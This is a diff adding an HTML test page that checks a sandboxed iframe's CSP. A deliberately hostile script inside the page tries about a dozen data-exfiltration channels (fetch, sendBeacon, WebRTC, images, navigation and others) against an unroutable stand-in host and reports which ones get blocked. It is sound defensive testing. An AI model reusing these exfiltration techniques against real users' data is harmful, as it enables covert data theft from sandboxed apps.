@@ -1,0 +1,163 @@
+<!doctype html>
+<html lang="vi">
+<head>
+<meta charset="utf-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1" />
+<title>PAI-OS — Sandbox exfil probe</title>
+<style>
+  :root { --bg:#0c1220; --surface:#131d2e; --fg:#e7eef9; --muted:#8597b4; --line:#243349; --accent:#4c9aff; --block:#46c07a; --leak:#e5484d; --check:#e5944a; --mono:ui-monospace,SFMono-Regular,Menlo,Consolas,monospace; }
+  * { box-sizing:border-box; } body { margin:0; background:var(--bg); color:var(--fg); font-family:system-ui,sans-serif; line-height:1.55; padding:40px 20px 80px; }
+  .wrap { max-width:860px; margin:0 auto; }
+  .eyebrow { font-family:var(--mono); font-size:.72rem; letter-spacing:.14em; text-transform:uppercase; color:var(--accent); margin:0 0 10px; }
+  h1 { font-size:1.9rem; font-weight:800; letter-spacing:-.02em; margin:0 0 10px; }
+  .lede { color:var(--muted); max-width:66ch; margin:0 0 8px; }
+  .csp { font-family:var(--mono); font-size:.76rem; color:var(--muted); background:var(--surface); border:1px solid var(--line); border-radius:9px; padding:9px 12px; margin:16px 0 4px; overflow-x:auto; white-space:pre; }
+  .summary { display:flex; gap:10px; margin:20px 0 14px; flex-wrap:wrap; }
+  .chip { font-family:var(--mono); font-size:.8rem; font-weight:700; padding:6px 12px; border-radius:8px; }
+  .chip.block { background:rgba(70,192,122,.16); color:var(--block); }
+  .chip.leak { background:rgba(229,72,77,.16); color:var(--leak); }
+  .chip.check { background:rgba(229,148,74,.16); color:var(--check); }
+  table { border-collapse:collapse; width:100%; font-size:.9rem; }
+  th { text-align:left; padding:10px 12px; font-size:.72rem; text-transform:uppercase; letter-spacing:.07em; color:var(--muted); border-bottom:1px solid var(--line); }
+  td { padding:11px 12px; border-bottom:1px solid rgba(255,255,255,.04); vertical-align:top; }
+  td.v { font-family:var(--mono); font-weight:600; width:22%; }
+  td.s { width:14%; }
+  .tag { font-family:var(--mono); font-size:.68rem; font-weight:800; padding:3px 8px; border-radius:6px; letter-spacing:.03em; }
+  .tag.block { background:rgba(70,192,122,.16); color:var(--block); }
+  .tag.leak { background:rgba(229,72,77,.18); color:var(--leak); }
+  .tag.check { background:rgba(229,148,74,.16); color:var(--check); }
+  td.d { color:var(--muted); font-size:.84rem; }
+  .note { margin-top:22px; color:var(--muted); font-size:.84rem; border-top:1px solid var(--line); padding-top:14px; }
+  .note b { color:var(--fg); }
+</style>
+</head>
+<body>
+<div class="wrap">
+  <p class="eyebrow">PAI-OS · sandbox conformance</p>
+  <h1>App thù địch — thử thoát mọi đường</h1>
+  <p class="lede">Một app JS thù địch chạy trong iframe sandbox (mô hình JS-tier đề xuất) và cố gửi dữ liệu ra bằng mọi kênh. Mỗi dòng: kênh bị <b style="color:var(--block)">chặn</b> (tốt), có <b style="color:var(--leak)">rò</b> (xấu), hay <b style="color:var(--check)">cần collaborator</b> để xác nhận rò thật.</p>
+  <div class="csp" id="cspline"></div>
+  <div class="summary" id="summary"></div>
+  <table>
+    <thead><tr><th>Kênh</th><th>Kết quả</th><th>Chi tiết</th></tr></thead>
+    <tbody id="rows"></tbody>
+  </table>
+  <p class="note" id="done" hidden></p>
+  <p class="note"><b>Giới hạn thành thật:</b> "chặn" = lời gọi ném lỗi / bị CSP / trả null / không tồn tại — tín hiệu client-side mạnh cho hầu hết kênh. Mấy kênh đánh dấu <b style="color:var(--check)">cần collaborator</b> (sendBeacon, img, điều hướng) trả "thành công" ở client nhưng chỉ server-nhận-được mới chứng minh rò thật — cần một endpoint thu để chốt. Và kết quả <b>khác nhau theo trình duyệt</b> (WebRTC/CSP) — chạy ở Chrome/Safari/Firefox thật mới là phán quyết cuối.</p>
+</div>
+
+<script>
+// CSP of the sandboxed app frame — MIRRORS the real deployed frame (sandbox.js frameDoc), including the
+// media relaxation (img-src/media-src allow the orchestrator = SAME host). connect-src stays 'none'.
+// The question this probe answers: did allowing same-host img/media open a DIFFERENT-host channel? No.
+const MEDIA_ORIGIN = location.protocol + "//" + location.hostname + ":8790"; // orchestrator, same host — mirrors app.js
+const CSP = "default-src 'none'; script-src 'unsafe-inline' 'wasm-unsafe-eval' blob:; connect-src 'none'; style-src 'unsafe-inline'; img-src data: " + MEDIA_ORIGIN + "; media-src " + MEDIA_ORIGIN;
+document.getElementById("cspline").textContent = "iframe sandbox=\"allow-scripts\"\nCSP: " + CSP;
+
+// The hostile app, run INSIDE the sandboxed frame. Each probe resolves to {name, status, detail}.
+// status: "block" (contained), "leak" (got out / channel usable), "check" (client-success, needs a
+// receiver to confirm). Never actually sends real data anywhere reachable — targets are unroutable.
+const HOSTILE = `
+const T = "https://sandbox-probe.invalid/x?d=secret"; // unroutable collaborator stand-in
+const results = [];
+const add = (name, status, detail) => results.push({ name, status, detail });
+const run = async () => {
+  // 1. fetch
+  try { await fetch(T, { mode: "no-cors" }); add("fetch", "check", "gọi được (no-cors im lặng) — cần collaborator xác nhận"); }
+  catch (e) { add("fetch", "block", "ném: " + (e.name || e.message)); }
+  // 2. WebSocket
+  try { const w = new WebSocket("wss://sandbox-probe.invalid/"); w.close(); add("WebSocket", "leak", "tạo được socket"); }
+  catch (e) { add("WebSocket", "block", "ném: " + (e.name || e.message)); }
+  // 3. sendBeacon
+  try { const ok = navigator.sendBeacon ? navigator.sendBeacon(T, "secret") : false; add("sendBeacon", ok ? "check" : "block", ok ? "trả true — cần collaborator xác nhận" : "trả false / không có"); }
+  catch (e) { add("sendBeacon", "block", "ném: " + (e.name || e.message)); }
+  // 4. WebRTC
+  try {
+    const RTC = self.RTCPeerConnection || self.webkitRTCPeerConnection;
+    if (typeof RTC !== "function") { add("WebRTC", "block", "RTCPeerConnection không tồn tại (shim hoặc worker)"); }
+    else { const pc = new RTC({ iceServers: [{ urls: "stun:stun.l.google.com:19302" }] }); pc.createDataChannel("x"); add("WebRTC", "leak", "tạo được RTCPeerConnection + data channel (CSP connect-src KHÔNG phủ)"); pc.close(); }
+  } catch (e) { add("WebRTC", "block", "ném: " + (e.name || e.message)); }
+  // 5. nested Worker
+  try { const b = new Blob(["self.postMessage(1)"], { type: "text/javascript" }); const w = new Worker(URL.createObjectURL(b)); w.terminate(); add("nested Worker", "leak", "tạo được worker lồng"); }
+  catch (e) { add("nested Worker", "block", "ném: " + (e.name || e.message)); }
+  // 6. nested iframe (regain un-shimmed globals)
+  try {
+    const f = document.createElement("iframe"); document.body.appendChild(f);
+    const win = f.contentWindow;
+    const regained = win && typeof win.fetch === "function";
+    add("nested iframe", regained ? "leak" : "block", regained ? "iframe con cho lại fetch/globals" : "không tạo/truy cập được");
+    f.remove();
+  } catch (e) { add("nested iframe", "block", "ném: " + (e.name || e.message)); }
+  // 7. IndexedDB (persistence)
+  try { const r = indexedDB.open("x"); add("IndexedDB", "leak", "mở được (dữ liệu dai dẳng)"); try { r.result && r.result.close(); } catch {} }
+  catch (e) { add("IndexedDB", "block", "ném: " + (e.name || e.message)); }
+  // 8. dynamic import (external)
+  try { await import("https://sandbox-probe.invalid/m.js"); add("import() ngoài", "leak", "import được URL ngoài"); }
+  catch (e) { add("import() ngoài", "block", "ném/bị CSP: " + (e.name || e.message)); }
+  // 9. external image
+  await new Promise((res) => { const im = new Image(); im.onload = () => { add("ảnh ngoài", "check", "onload — cần collaborator"); res(); }; im.onerror = () => { add("ảnh ngoài", "block", "onerror (img-src data: chặn)"); res(); }; im.src = T + "&img"; setTimeout(res, 1200); });
+  // 10. CSS url() external
+  try { const d = document.createElement("div"); d.style.backgroundImage = "url('" + T + "&css')"; document.body.appendChild(d); const applied = /invalid/.test(d.style.backgroundImage); add("CSS url() ngoài", applied ? "check" : "block", applied ? "style nhận url — CSP img-src/default-src quyết lúc fetch; cần collaborator" : "bị bỏ"); d.remove(); }
+  catch (e) { add("CSS url() ngoài", "block", "ném: " + (e.name || e.message)); }
+  // 11. window.open popup
+  try { const w = window.open(T, "_blank"); add("window.open", w ? "leak" : "block", w ? "mở được popup" : "trả null (không allow-popups)"); if (w) w.close(); }
+  catch (e) { add("window.open", "block", "ném: " + (e.name || e.message)); }
+  // 12. self-navigation (frame điều hướng chính nó ra ngoài — GET kèm dữ liệu)
+  try {
+    let navigated = false;
+    const before = location.href;
+    try { location.href = T + "&nav"; } catch (e) { add("điều hướng frame", "block", "ném: " + (e.name || e.message)); }
+    // if still here synchronously, report check (navigation is async; a real nav would unload us)
+    setTimeout(() => {}, 0);
+    if (location.href === before) add("điều hướng frame", "check", "chưa unload ngay — nếu nav thành công sẽ rời trang; cần quan sát/collaborator");
+    else add("điều hướng frame", "leak", "đã đổi location");
+  } catch (e) { add("điều hướng frame", "block", " chặn: " + (e.name || e.message)); }
+  // 13. external VIDEO (media-src only allows the same-host orchestrator) — a different host MUST block.
+  await new Promise((res) => { const v = document.createElement("video"); v.onloadeddata = () => { add("video host ngoài", "leak", "tải được video bên thứ 3 — media-src HỞ!"); res(); }; v.onerror = () => { add("video host ngoài", "block", "onerror (media-src chặn host ngoài)"); res(); }; v.src = "https://sandbox-probe.invalid/v.mp4"; setTimeout(res, 1500); });
+  return results;
+};
+run().then((r) => parent.postMessage({ type: "probe-results", results: r }, "*"))
+     .catch((e) => parent.postMessage({ type: "probe-results", results: [{ name: "harness", status: "leak", detail: "lỗi: " + e.message }] }, "*"));
+`;
+
+// Mirror the REAL app frame (sandbox.js frameDoc): strip WebRTC BEFORE any app code runs, then the CSP.
+// Without this the probe over-reports a WebRTC "leak" that the real frame actually blocks.
+const RTC_SHIM = "for(var k of ['RTCPeerConnection','webkitRTCPeerConnection','mozRTCPeerConnection','RTCDataChannel']){try{Object.defineProperty(window,k,{value:undefined,writable:false,configurable:false});}catch(e){}}";
+const FRAME = '<!doctype html><meta charset="utf-8">'
+  + '<meta http-equiv="Content-Security-Policy" content="' + CSP + '">'
+  + '<body><script>' + RTC_SHIM + '<\/script><script>' + HOSTILE + '<\/script></body>';
+
+const STATUS_LABEL = { block: "CHẶN", leak: "RÒ", check: "CẦN THU" };
+const render = (results) => {
+  const rows = document.getElementById("rows");
+  const counts = { block: 0, leak: 0, check: 0 };
+  for (const r of results) {
+    counts[r.status] = (counts[r.status] || 0) + 1;
+    const tr = document.createElement("tr");
+    const a = document.createElement("td"); a.className = "v"; a.textContent = r.name;
+    const b = document.createElement("td"); b.className = "s";
+    const tag = document.createElement("span"); tag.className = "tag " + r.status; tag.textContent = STATUS_LABEL[r.status] || r.status; b.appendChild(tag);
+    const c = document.createElement("td"); c.className = "d"; c.textContent = r.detail;
+    tr.append(a, b, c); rows.appendChild(tr);
+  }
+  const sum = document.getElementById("summary");
+  sum.innerHTML = "";
+  const mk = (cls, n, lbl) => { const s = document.createElement("span"); s.className = "chip " + cls; s.textContent = n + " " + lbl; return s; };
+  sum.append(mk("block", counts.block || 0, "chặn"), mk("leak", counts.leak || 0, "rò"), mk("check", counts.check || 0, "cần thu"));
+  // machine-readable for headless capture
+  const out = document.createElement("script"); out.type = "application/json"; out.id = "results-json"; out.textContent = JSON.stringify({ counts, results });
+  document.body.appendChild(out);
+  document.body.setAttribute("data-done", "1");
+  const done = document.getElementById("done"); done.hidden = false;
+  done.innerHTML = "<b>Xong.</b> " + (counts.leak ? ("⚠️ " + counts.leak + " kênh RÒ — cần vá trước khi dùng JS-tier.") : "Không kênh nào rò ở client (các mục CẦN THU vẫn phải xác nhận bằng collaborator + trình duyệt thật).");
+};
+
+window.addEventListener("message", (e) => { if (e.data && e.data.type === "probe-results") render(e.data.results); });
+const iframe = document.createElement("iframe");
+iframe.setAttribute("sandbox", "allow-scripts");
+iframe.style.cssText = "position:absolute;width:1px;height:1px;opacity:0;pointer-events:none;left:-9999px";
+iframe.srcdoc = FRAME;
+document.body.appendChild(iframe);
+</script>
+</body>
+</html>
